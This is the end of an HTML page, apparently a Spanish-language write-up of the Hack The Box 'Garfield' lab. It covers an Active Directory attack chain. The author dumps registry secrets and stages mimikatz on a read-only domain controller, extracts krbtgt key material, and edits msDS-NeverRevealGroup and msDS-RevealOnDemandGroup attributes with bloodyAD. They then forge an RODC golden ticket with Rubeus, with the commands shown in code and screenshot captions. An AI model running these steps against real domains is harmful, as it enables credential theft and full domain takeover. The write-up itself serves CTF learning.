+          <p>Vamos a tratar de dumpearnos los secretos entrando directamente como administrador en RODC01</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/74.png" alt="Impacket v0.14.0.dev0+20251204.163933.2347bd3f - Copyright Fortra, LLC and its affiliated " width="1182" height="408" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/75.png" alt="PS C:\Temp reg save HKLM\security security.save" width="622" height="236" loading="lazy" decoding="async"></figure>
+          <p>Los pasamos a nuestra máquina</p>
+          <p>Ahora, para traerlos vamos a usar PSUpload pero debemos crear un redirector en el agente para que la conexión llegue a nuestra máquina y que puedan llegar a nosotros los archivos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/76.png" alt="Agent : GARFIELD\l.wilson_adm@DC01 » listener_add --addr 192.168.100.1:8080 --to 10.10.1" width="1538" height="338" loading="lazy" decoding="async"></figure>
+          <p>Vamos a ver si podemos llegar</p>
+          <p>Esta es la</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/77.png" alt="Link-local IPv6 Address . . . . . : feB0::c4ff:5747:1d3c: fha@%9" width="880" height="574" loading="lazy" decoding="async"></figure>
+          <p>Ok, el listener no nos funciona porque debemos ser administradores para poder entablar un reverse</p>
+          <p>Y eso lo comprobamos con netsh</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/78.png" alt="*Evil-WinRM* PS C:\Temp C:\Windows\system32\netsh.exe interface portproxy add v4tov4 list" width="1868" height="165" loading="lazy" decoding="async"></figure>
+          <p>Vamos a ver si con chisel podemos traernos ese puerto</p>
+          <p>No nos deja tampoco</p>
+          <p>Vamos a intentar de otra forma</p>
+          <p>Entonces, más fácil</p>
+          <p>Vamos a subir nc.exe al compartido</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/79.png" alt=" smbclient //DCO1.garfield.htb/SYSVOL --use-kerberos=required --no-pass" width="1202" height="305" loading="lazy" decoding="async"></figure>
+          <p>Y desde RODC01 lo descargamos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/80.png" alt="PS C:\Temp cp \\DC@1.garfield.htb\SYSVOL\garfield.htb\scripts\nc.exe nc.exe" width="928" height="383" loading="lazy" decoding="async"></figure>
+          <p>Ahora, el nc.exe lo usamos para transferirnos los .save a la máquina que estamos como l.wilson_adm</p>
+          <p>No funciona</p>
+          <p>Lo mas probable es que DC01 no permita conexiones salientes</p>
+          <p>Pero como somos Administradores en RODC01 vamos a transferirnos el mimikatz para extraer la sam</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/81.png" alt="Temp cp \\DCO1.garfield.htb\SYSVOL\garfield.htb\scripts\mimikatz.exe mimikatz.exe" width="1148" height="382" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/82.png" alt="## / \ ## /*xx Benjamin DELPY “gentilkiwi’ ( benjamin@gentilkiwi.com )" width="874" height="727" loading="lazy" decoding="async"></figure>
+          <p>Parece que la única ruta que podemos tomar es la de cambiar la contraseña de krbtgt_8245</p>
+          <p>Vamos a ver las políticas de contraseñas</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/83.png" alt=" nxc smb RODCO1.garfield.htb" width="1757" height="522" loading="lazy" decoding="async"></figure>
+          <p>Vamos a usar el mimikatz para ver el hash NTLM directamente de krbtgt_8245</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/84.png" alt="PS C:\Temp .\mimikatz.exe privilege::debug Lsadump::lsa /patch /name:krbtgt 8245 exit" width="1053" height="492" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/85.png" alt="SMB 192.168.100.2 445 RODCO1 * Windows 10 / Server 2019 Build 17763 x64 (name:RODCO1) (d" width="1709" height="138" loading="lazy" decoding="async"></figure>
+          <p>Puede ser que sí</p>
+          <p>Vamos a forjarnos un TGT como administrador (Golden Ticket)</p>
+          <pre data-language=""><code>&lt;redacted&gt;</code></pre>
+          <p>Pero debemos tener en cuenta que este debe ser un RODC golden ticket</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/86.png" alt="C:\Temp .\minikatz.exe privilege: :debug” lsadump::lsa /patch /name:krbtgt 8245 exit" width="1038" height="633" loading="lazy" decoding="async"></figure>
+          <p>Ok, el hash del krbtgt_8245 se mantiene</p>
+          <p>Entonces, lo que debemos forjar es un RODC Golden Ticket</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/87.png" alt="There are Impacket scripts for each step of a golden ticket creation : retrieving the" width="895" height="661" loading="lazy" decoding="async"></figure>
+          <p>Ok, primero, para verificar que sí vale, vamos a usarlo desde rubeus, luego tratamos de hacerlo desde linux con impacket</p>
+          <p>Bueno, para rubeus necesitamos el AesKey</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/88.png" alt=".\mimikatz.exe privilege::debug” lsadump::lsa /inject /name:krbtgt 8245 exit" width="922" height="200" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/89.png" alt="Default Salt : GARFIELD.HTBkrbtgt_ 8245" width="1167" height="407" loading="lazy" decoding="async"></figure>
+          <pre data-language=""><code>aes256: &lt;redacted&gt;
+NTLM:   &lt;redacted&gt;
+Domain SID: S-1-5-21-2502726253-3859040611-225969357
+rodcNumber: 8245</code></pre>
+          <pre data-language=""><code>.\Rubeus.exe golden /rodcNumber:8245 &lt;redacted&gt; /user:Administrator /id:500 /domain:garfield.htb /sid:S-1-5-21-2502726253-3859040611-225969357  /nowrap</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/90.png" alt="* SID : 5-1-5-21-2502726253-3859040611-225969357" width="1919" height="881" loading="lazy" decoding="async"></figure>
+          <p>Luego tenemos que hacerlo firmar</p>
+          <pre data-language=""><code>.\Rubeus.exe asktgs /enctype:aes256 /keyList /service:krbtgt/garfield.htb /dc:DC01.garfield.htb /ticket:&lt;base64_del_paso_1&gt; /nowrap</code></pre>
+          <p>No funciona</p>
+          <p>Investigando acerca de lo RODC, sabemos que estos se usan como ....</p>
+          <p>Almacenan contraseñas, entonces, nosotros podemos enumerar qué contraseñas tiene el RODC cacheadas</p>
+          <pre data-language=""><code>$RocData = Get-ADComputer RODC01$ -Property *
+$RocData.'msDS-RevealedUsers'</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/91.png" alt="000090001000000134FB21E0300000066BBOBAAF89CCD47A0E704FEB66EB000304000000000000030400000000" width="1676" height="456" loading="lazy" decoding="async"></figure>
+          <p>Tiene la del Administrador? y la de krbtgt_8245</p>
+          <p>Entonces, como nosotros ya somos administradores en RODC01, podemos tratar de ver estas credenciales</p>
+          <p>Y no podemos, salen vacías</p>
+          <p>Pero, los ROD pueden crear un cierto tipo de "golden ticket" que solo sirve para los usuarios para los cuales tengan cacheadas las contraseñas</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/92.png" alt="C:\Temp .\mimikatz privilege::debug kerberos::golden /admin:Administrator /domain:garf" width="1919" height="811" loading="lazy" decoding="async"></figure>
+          <p>Bueno, nos da un error</p>
+          <p>YYY, después de comernos la cabeza por DÍAS resulta que la versión de rubeus que tenemos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/93.png" alt="v2.2.0" width="586" height="183" loading="lazy" decoding="async"></figure>
+          <p>Tiene un bug en la parte de RODC</p>
+          <p>Vamos a descargar la versión más actualizada</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/94.png" alt="*Evil-WinRM* PS C:\Temp .\Rubeus.exe" width="626" height="278" loading="lazy" decoding="async"></figure>
+          <p>Entonces, una cosa, recordemos que el concepto de Rubeus es el siguiente, tiene objetos a los cuales puede cachear las credenciales, los mismos se guardan en la propiedad msDS-RevealedUsers y tambien tiene un propiedad para los cuales nunca puede cachear la contraseña, se guardan en esta propiedad msDS-NeverRevealGroup.</p>
+          <p>Y bueno, para que el golden ticket o el ataque de keylist sea efectivo, el usuario o el objeto del cuál queramos ver la credencial, debe estar en msDS-RevealOnDemandGroup y ningún grupo del cuál el sea miembro estar en msDS-NeverRevealGroup</p>
+          <p>Entonces, vamos a revisar</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/95.png" alt="CN=Denied RODC &lt;redacted&gt; Replication Group,CN=Users,DC=garfield,DC=htb" width="814" height="229" loading="lazy" decoding="async"></figure>
+          <p>El gruño de Administradores sí está por lo que puede que el Golden ticket no nos vaya a funcionar</p>
+          <p>Incluso, si nosotros lo intentamos sin haber sacado el grupo de la propiedad</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/96.png" alt="R64Y j dvHHIy4MK c4CZUn 1uGAEDNVBEQupoD6bW/ &lt;redacted&gt; j jAub7ezSdnFZpLgB1S36wFM7y" width="1919" height="733" loading="lazy" decoding="async"></figure>
+          <p>Pues no nos deja</p>
+          <p>Vamos a modificarle las propiedades</p>
+          <p>A ver, entonces, como ya estoy en otro día y no tengo la shell del administrador en RODC01, y me da pereza hacer el RBCD ajaja, vasmoa a hacerlo por el otro camino</p>
+          <p>Si recordamos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/97.png" alt="TIER T@GARFIELDHTB  RODC ADMINISTRATORS@GARFIELD.HTB" width="790" height="178" loading="lazy" decoding="async"></figure>
+          <p>El usuario l.wilson_adm podría agregarse al grupo RodcAdministrators</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/98.png" alt="*Evil-WinRM* PS C:\Temp Add-DomainGroupMember -Identity 'RODC Administrators' -Member 'l." width="1151" height="84" loading="lazy" decoding="async"></figure>
+          <p>Podemos tratar de cambiar el atributo</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/99.png" alt="msDS-NeverRevealGroup: CN=Denied RODC &lt;redacted&gt; Replication Group,CN=Users,DC=garfield,DC=h" width="1911" height="223" loading="lazy" decoding="async"></figure>
+          <p>Vamos a settearle todos menos el de Administrators</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/100.png" alt=" bloodyAD -u 'l.wilson_adm' -p '&lt;redacted&gt;' --host 10.129.17.236 -d garfield.htb set ob" width="1919" height="159" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/101.png" alt="msDS-NeverRevealGroup: CN=Denied RODC &lt;redacted&gt; Replication Group,CN=Users,DC=garfield,DC=h" width="1919" height="216" loading="lazy" decoding="async"></figure>
+          <p>Verifiquemos que el usuario Administrator esté en msDS-RevealOnDemandGroup</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/102.png" alt=" bloodyAD -u 'l.wilson_adm' -p '&lt;redacted&gt;' --host 10.129.17.236 -d garfield.htb get ob" width="1792" height="218" loading="lazy" decoding="async"></figure>
+          <p>No está, vamos a añadirlo</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/103.png" alt=" bloodyAD -u 'l.wilson_adm' -p '&lt;redacted&gt;' --host 10.129.17.236 -d garfield.htb set ob" width="1919" height="182" loading="lazy" decoding="async"></figure>
+          <p>Ahora vamos a tratar de nuevo el ataque de key lis</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/104.png" alt="*Evil-WinRM* PS C:\Temp .\Rubeus.exe golden /rodcNumber:8245 /aes256:d6c93cbe006372adb840" width="1918" height="606" loading="lazy" decoding="async"></figure>
+          <p>Ok, el keylist no funcionó</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/105.png" alt="hwD1ibk5r2/z5e0KWSc8+svHAjKcvL70xHq9Rr fIBSU6CGSS3KaKEeo/I2QhFSGT jJgkmCoz3gGg3/NZQUWBYyYr" width="1919" height="689" loading="lazy" decoding="async"></figure>
+          <p>Pero intentemos con el golden y pedir un TGS</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/106.png" alt="Kh/RSbAE tW+h+DIGIUb/7JpLL88dKbxaMch17r0aX1IRfsKNM2cUXnd4xnsL/wg33MpayusM6bIRbNT/7zwv jHe" width="1919" height="294" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/107.png" alt="Kh/RSbAE tW+h+DIGIUb/7JpLL88dKbxaMch17r0aX1IRfsKNM2cUXnd4xnsL/wg33MpayusM6bIRbNT/7zwv jHe" width="1919" height="704" loading="lazy" decoding="async"></figure>
+          <p>Me voy a pegar un tiro</p>
+          <p>Nos faltó una cosa!! Agregar al usuario Administrator al grupo "Allowed RODC &lt;redacted&gt; Replication Group"</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/108.png" alt=" bloodyAD -u l.wilson_adm -p '&lt;redacted&gt;' --host 10.129.17.236 -d garfield.htb add grou" width="1919" height="622" loading="lazy" decoding="async"></figure>
+          <p>No tenemos permisos para eso</p>
+          <p>Vamos a revisar los grupos en msDS-NeverReveal</p>
+          <p>NO está</p>
+          <p>Pero bueno, vamos a vaciarlo solo por si acaso</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/109.png" alt=" bloodyAD -u 'l.wilson_adm' -p '&lt;redacted&gt;' --host 10.129.17.236 -d garfield.htb set ob" width="1357" height="136" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/110.png" alt=" bloodyAD -u 'l.wilson_adm' -p '&lt;redacted&gt;' --host 10.129.17.236 -d garfield.htb get ob" width="1447" height="149" loading="lazy" decoding="async"></figure>
+          <p>Lo intentamos ahora</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/111.png" alt="* Using domain controller: DC@1.garfield.htb (fe8@::d108:6adc:4ec3:35f6%7)" width="1919" height="842" loading="lazy" decoding="async"></figure>
+          <p>Tenemos el ticket</p>
+          <p>Vamos a convertirlo a ccache</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/112.png" alt="INFO:root:Parsing kirbi file /home/lordvortex/Academy/HTB/Garfield/content/Administrator_t" width="1189" height="156" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/garfield/113.png" alt="Impacket v0.14.0.dev0+20251204.163933.2347bd3f - Copyright Fortra, LLC and its affiliated " width="1205" height="465" loading="lazy" decoding="async"></figure>
+          <p>Estamos dentro</p>
+        </div>
+  </article>
+</body>
+</html>
